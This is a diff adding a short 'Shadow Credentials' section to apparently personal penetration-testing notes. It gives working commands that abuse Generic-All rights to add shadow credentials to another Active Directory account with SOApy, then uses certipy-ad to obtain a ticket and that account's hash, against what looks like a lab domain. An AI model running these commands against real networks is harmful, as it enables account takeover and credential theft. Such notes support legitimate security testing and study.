@@ -945,5 +945,29 @@ bofhound -i data.txt
 
 -----------------
 
+### Shadow Credentials
+
+------------------
+
+- With `Generic-All`, a user can request for shadow credentials with `SOApy`.
+
+```bash
+python3 soa.py millennium.corp/tester:'Pencil Testers'@10.1.122.209 --shadow-target sully --shadow-creds add
+```
+
+<img width="1907" height="503" alt="image" src="https://github.com/user-attachments/assets/dee13fa9-dbe7-4e5d-9881-ffbbd8de2b8a" />
+
+- Use `certipy-ad` to request for ticket and get hash
+
+```bash
+certipy-ad auth -pfx 9ojCu7WS.pfx -dc-ip 10.1.122.209  -debug -password 'CHZgvcTSBALijK5ghsr4' -username 'sully' -domain 'millennium.corp'
+```
+
+<img width="1704" height="711" alt="image" src="https://github.com/user-attachments/assets/24a0ac20-d546-4417-8145-0c4238b9c57b" />
+
+
+----------------
+
+
 
 
